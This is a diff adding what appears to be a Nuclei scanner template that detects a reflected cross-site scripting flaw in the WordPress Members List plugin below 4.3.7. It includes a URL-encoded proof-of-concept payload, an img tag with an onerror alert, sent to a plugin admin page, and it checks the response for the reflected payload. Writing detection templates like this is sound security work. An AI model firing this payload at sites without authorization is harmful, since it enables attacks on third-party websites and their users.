@@ -1,0 +1,40 @@
+id: members-list-xss
+name: WordPress Members List <4.3.7 - Cross-Site Scripting
+author: Akincibor
+severity: medium
+description: WordPress Members List 4.3.7 does not sanitize and escape some parameters in various pages before outputting them back, leading to reflected cross-site scripting vulnerabilities.
+tags:
+- wp
+- wordpress
+- wp-plugin
+- xss
+- wpscan
+- vuln
+- nuclei
+references:
+- https://wpscan.com/vulnerability/d13f26f0-5d91-49d7-b514-1577d4247648
+info:
+  cwe-id: CWE-79
+  cvss-score: 5.4
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /wp-content/plugins/members-list/admin/view/user.php?page=%22%3E%3Cimg%20src%20onerror=alert(document.domain)%20x
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"><img src onerror=alert(document.domain) x'
+    - wrap tern-wrap
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
